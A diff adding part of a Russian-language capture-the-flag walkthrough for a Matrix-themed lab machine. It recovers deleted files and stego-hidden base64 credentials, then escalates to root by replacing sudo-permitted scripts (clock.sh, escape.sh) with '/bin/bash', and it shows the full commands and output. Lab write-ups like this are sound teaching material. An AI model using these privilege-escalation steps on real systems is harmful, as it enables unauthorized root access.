@@ -223,4 +223,159 @@
   neo@matrix:~$
 ```
 
+4.Посмотрим что интересного есть у этого пользователя:
+```bash
+  neo@matrix:~$ ls
+  hint.txt
+  neo@matrix:~$ cat hint.txt 
+  
+  “In the Matrix, nothing truly disappears. 
+          Look beyond the visible. 
+                  Explore the hidden sectors to restore what was lost.”
+  
+  neo@matrix:~$ ls -la
+  total 36
+  drwx------ 4 neo  neo  4096 Aug 11 08:25 .
+  drwxr-xr-x 5 root root 4096 Aug 17  2024 ..
+  -rw------- 1 neo  neo  1303 Aug 17  2024 .bash_history
+  -rw-r--r-- 1 neo  neo   220 Aug 17  2024 .bash_logout
+  -rw-r--r-- 1 neo  neo  3637 Aug 17  2024 .bashrc
+  drwx------ 2 neo  neo  4096 Aug 11 08:25 .cache
+  drwxr-xr-x 3 neo  neo  4096 Aug 11 08:28 .hidden
+  -rw-r--r-- 1 root root  132 Aug 17  2024 hint.txt
+  -rw-r--r-- 1 neo  neo   675 Aug 17  2024 .profile
+  neo@matrix:~$ cd .hidden/
+  neo@matrix:~/.hidden$ ls
+  disk_image.img
+```
+Нашли img файл. Попробуем восстановить возможные удалённые файлы с помощью ```bash extundelete --restore-all```:
+```
+  extundelete — это утилита для восстановления удалённых файлов с файловых систем ext3/ext4 (Linux).
+      
+  Когда вы удаляете файл в Linux, он физически остаётся на диске, пока его место не будет перезаписано новыми данными. extundelete ищет эти "остатки" и восстанавливает их.
+```
+```bash
+  neo@matrix:~/.hidden$ extundelete --restore-all disk_image.img 
+  WARNING: Extended attributes are not restored.
+  Loading filesystem metadata ... 13 groups loaded.
+  Loading journal descriptors ... 24 descriptors loaded.
+  Searching for recoverable inodes in directory / ... 
+  2 recoverable inodes found.
+  Looking through the directory structure for deleted files ... 
+  Restored inode 12 to file RECOVERED_FILES/image.jpg.v1
+  Restored inode 13 to file RECOVERED_FILES/flag.txt.v1
+  0 recoverable inodes still lost.
+  neo@matrix:~/.hidden$ ls
+  disk_image.img  RECOVERED_FILES
+  neo@matrix:~/.hidden$ cd RECOVERED_FILES/
+  neo@matrix:~/.hidden/RECOVERED_FILES$ ls
+  flag.txt image.jpg
+  neo@matrix:~/.hidden/RECOVERED_FILES$ cat flag.txt
+  CTF{D3L3T3D_FL4G}
+```
+Восстановили какую-то информацию - 1й флаг и .jpg. Пробуем вытащить скрытую информацию из этого jpg:
+```bash
+  neo@matrix:~/.hidden/RECOVERED_FILES$ steghide extract -sf image.jpg
+  Enter passphrase:
+  wrote extracted data to "backup.txt".
+  neo@matrix:~/.hidden/RECOVERED_FILES$ ls
+  backup.txt  flag.txt  image.jpg
+  neo@matrix:~/.hidden/RECOVERED_FILES$ cat  backup.txt 
+  ??????????????? ????????
+  ??????????? ?????????????
+  ?????????? ?????????????????
+  dHJpbml0eSBQMnNzdzByZA==
+  ????????????? ???????????????
+  ???????????????? ?????????????
+  ?????? ?????????????
+  ?????? ???????
+  ????????? ?????????????
+```
+Нашли файл со строкой, шифровонной по base64. Расшифруем:
+```bash
+  neo@matrix:~/.hidden/RECOVERED_FILES$ echo 'dHJpbml0eSBQMnNzdzByZA==' | base64 -d
+  trinity P2ssw0rd
+```
+Попробуем зайти по найденным логину и паролю через ssh:
+```bash
+  neo@matrix:~/.hidden/RECOVERED_FILES$ su trinity
+  Password: 
+  trinity@matrix:/home/neo/.hidden/RECOVERED_FILES$ sudo -l
+  Matching Defaults entries for trinity on matrix:
+      env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+  
+  User trinity may run the following commands on matrix:
+      (morpheus) NOPASSWD: /home/trinity/clock.sh
+  trinity@matrix:/home/neo/.hidden/RECOVERED_FILES$ cd /home/trinity
+  trinity@matrix:~$ ls 
+  flag.txt
+  trinity@matrix:~$ cat flag.txt 
+  CTF{N30_th3_0n3}
+```
+Мы зашли и нашли 2й флаг, а также то, что файл clock.sh может исполнятся пользователем morpheus с sudo без пароля. Создадим его с нужным нам скриптом и запустим:
+```bash
+  trinity@matrix:~$ touch clock.sh
+  trinity@matrix:~$ echo '/bin/bash' > clock.sh 
+  trinity@matrix:~$ chmod +x clock.sh 
+  trinity@matrix:~$ sudo -u morpheus /home/trinity/clock.sh
+  morpheus@matrix:~$
+```
+И мы morpheus!
 
+```bash
+  morpheus@matrix:~$ sudo -l
+  Matching Defaults entries for morpheus on matrix:
+      env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+  
+  User morpheus may run the following commands on matrix:
+      (ALL) NOPASSWD: /home/morpheus/escape.sh
+  morpheus@matrix:~$ cd /home/morpheus/
+  morpheus@matrix:/home/morpheus$ ls
+  escape.sh
+  morpheus@matrix:/home/morpheus$ ls -la
+  total 28
+  drwxr-xr-x 2 morpheus morpheus 4096 Aug 17  2024 .
+  drwxr-xr-x 5 root     root     4096 Aug 17  2024 ..
+  -rw------- 1 morpheus morpheus  629 Aug 17  2024 .bash_history
+  -rw-r--r-- 1 morpheus morpheus  220 Aug 17  2024 .bash_logout
+  -rw-r--r-- 1 morpheus morpheus 3637 Aug 17  2024 .bashrc
+  -rw-r--r-- 1 root     root      104 Aug 17  2024 escape.sh
+  -rw-r--r-- 1 morpheus morpheus  675 Aug 17  2024 .profile
+  morpheus@matrix:/home/morpheus$ cat escape.sh 
+  #!/bin/bash
+  
+  echo "“The Matrix is everywhere. It is all around you. Even now, in this very room.” "
+```
+Мы нашли информацию, о том, что скрипт escape.sh может исполнятся с sudo без пароля. Но также, мы замечаем, что ничего мы сейчас сделать с этим файлом не можем, так как файл полностью под рутом. Значит, попробуем его удалить и перезаписать под нашим пользователем:
+```bash
+  echo "“The Matrix is everywhere. It is all around you. Even now, in this very room.” "
+  morpheus@matrix:/home/morpheus$ rm escape.sh 
+  rm: remove write-protected regular file ‘escape.sh’? y
+  morpheus@matrix:/home/morpheus$ ls
+  morpheus@matrix:/home/morpheus$ touch escape.sh
+  morpheus@matrix:/home/morpheus$ echo '/bin/bash' > escape.sh 
+  morpheus@matrix:/home/morpheus$ chmod +x escape.sh
+  morpheus@matrix:/home/morpheus$ sudo ./escape.sh 
+  root@matrix:/home/morpheus# id
+  uid=0(root) gid=0(root) groups=0(root)
+  root@matrix:/home/morpheus# cd /root
+  root@matrix:/root# ls
+  root.txt
+  root@matrix:/root# cat root.txt 
+   _  _  _       _                                               _             
+  (_)(_)(_)     | |                            _             _  | |            
+   _  _  _ _____| | ____ ___  ____  _____    _| |_ ___     _| |_| |__  _____   
+  | || || | ___ | |/ ___) _ \|    \| ___ |  (_   _) _ \   (_   _)  _ \| ___ |  
+  | || || | ____| ( (__| |_| | | | | ____|    | || |_| |    | |_| | | | ____|  
+   \_____/|_____)\_)____)___/|_|_|_|_____)     \__)___/      \__)_| |_|_____)  
+                                                                               
+                           _                       _     _                     
+                          | |                     | |   | |                    
+          ____ _____ _____| |    _ _ _  ___   ____| | __| |                    
+         / ___) ___ (____ | |   | | | |/ _ \ / ___) |/ _  |                    
+        | |   | ____/ ___ | |   | | | | |_| | |   | ( (_| |_                   
+        |_|   |_____)_____|\_)   \___/ \___/|_|    \_)____(_)                  
+                                                                               
+                  CTF{Y0u_H4v3_4w4k3n3d_T3H_R34L_W0RLD}
+```
+И вот мы получили права доступа пользователя root и нашли наш последний флаг)
